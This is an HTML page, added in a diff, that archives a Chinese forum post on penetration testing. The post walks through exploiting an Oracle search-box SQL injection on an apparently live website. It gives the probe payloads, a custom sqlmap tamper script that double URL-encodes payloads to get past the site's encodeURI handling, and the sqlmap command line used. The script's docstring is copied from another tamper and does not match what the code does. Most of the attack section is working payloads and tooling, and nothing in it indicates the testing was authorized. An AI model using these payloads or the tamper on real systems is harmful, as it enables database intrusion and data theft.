@@ -1,0 +1,205 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>编写简单tamper绕过encode编码</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>编写简单tamper绕过encode编码</h1>
+
+<div class="meta">
+
+作者：slls124
+
+<br>
+
+发布时间：2017-01-14 09:59:35
+
+<br>
+
+浏览：5156
+
+&nbsp;&nbsp;
+
+评论：11
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">编写简单tamper绕过encode编码</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2017-01-14 09:59:35</span>
+<span class="meta_comments"><a href="articles-37790.html#comments">11</a></span>
+                        <span class="meta_author"><a href="members-profile-3736.html" title="slls124" rel="author" class="article-meta-data"><i class="fa fa-user"></i>slls124</a></span>
+                        <span class="meta_eyes">5156</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><br>
+<br>
+0x00&nbsp;&nbsp;环境 <br>
+遇到 一个搜索框<br>
+通过输入以下 内容：<br>
+123&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;返回正常<br>
+123%' and '%'='&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;返回正常<br>
+123%' and '%'=' a&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;返回 为空 <br>
+123%‘--&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; 返回正常<br>
+123%' and (select 113 from dual)=123--&nbsp;&nbsp;返回正常<br>
+<br>
+初步判定 为<strong> oracle的 搜索型注入</strong><br>
+<br>
+0x01 遇到问题<br>
+按照一般的做法截包然后提交给 sqlmap，但是奇怪的sqlmap竟然无法识别出注入点&nbsp;&nbsp;<img src="images/smilies/default/bq69.gif" smilieid="440" border="0" alt=""> <br>
+<br>
+截包看了下手工注入的数据包，发现%变成了%2525&nbsp;&nbsp;<img src="images/smilies/default/bq67.gif" smilieid="438" border="0" alt="">&nbsp; &nbsp; <br>
+因此考虑到url编码了<br>
+<br>
+然后查看源码<div id="code0"><pre><code class="javascript">&amp;classcode="+classcode+"&amp;keyName="+encodeURI(encodeURI(keyName)));</code></pre></div>果然是encodeURI编码，并且是两次 <br>
+<br>
+0x02 解决问题<br>
+<br>
+查看了下sqlmap自带的tamper，好像还没有针对这种的编码<br>
+于是 找了个最简单的 tamper做模板，简单修改了下代码，代码如下<div id="code1"><pre><code class="py">#!/usr/bin/env python<br>
+<br>
+"""<br>
+Copyright (c) 2006-2016 sqlmap developers ([url]http://sqlmap.org/[/url])<br>
+See the file 'doc/COPYING' for copying permission<br>
+"""<br>
+<br>
+import re<br>
+from urllib import quote<br>
+from lib.core.data import kb<br>
+from lib.core.enums import PRIORITY<br>
+<br>
+__priority__ = PRIORITY.NORMAL<br>
+<br>
+def dependencies():<br>
+&nbsp; &nbsp; pass<br>
+<br>
+def tamper(payload, **kwargs):<br>
+&nbsp; &nbsp; """<br>
+&nbsp; &nbsp; Replaces each keyword character with lower case value<br>
+<br>
+&nbsp; &nbsp; Tested against:<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;* Microsoft SQL Server 2005<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;* MySQL 4, 5.0 and 5.5<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;* Oracle 10g<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;* PostgreSQL 8.3, 8.4, 9.0<br>
+<br>
+&nbsp; &nbsp; Notes:<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;* Useful to bypass very weak and bespoke web application firewalls<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; that has poorly written permissive regular expressions<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;* This tamper script should work against all (?) databases<br>
+<br>
+&nbsp; &nbsp; &gt;&gt;&gt; tamper('INSERT')<br>
+&nbsp; &nbsp; 'insert'<br>
+&nbsp; &nbsp; """<br>
+<br>
+&nbsp; &nbsp; retVal = payload<br>
+&nbsp; &nbsp; retVal = quote(quote(retVal))<br>
+<br>
+&nbsp; &nbsp; &nbsp; &nbsp; <br>
+&nbsp; &nbsp; return retVal</code></pre></div>然后sqlmap加载改 tamper<br>
+sqlmap.py -r c:\tmp\1.txt -p keyName --random-agent --tamper urlencode2<br>
+<br>
+sqlmap成功确认为 oracle注入<br>
+<img src="images/smilies/default/bq66.gif" smilieid="437" border="0" alt=""> <br>
+<br>
+<br>
+TCV：5</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="../images/uc_server/images/noavatar_middle.gif" class="dzavatar"><div class="description"><a class="bio" href="members-profile-3736.html"><span>slls124</span></a><span class="posts">108篇文章</span><span class="posts">737篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
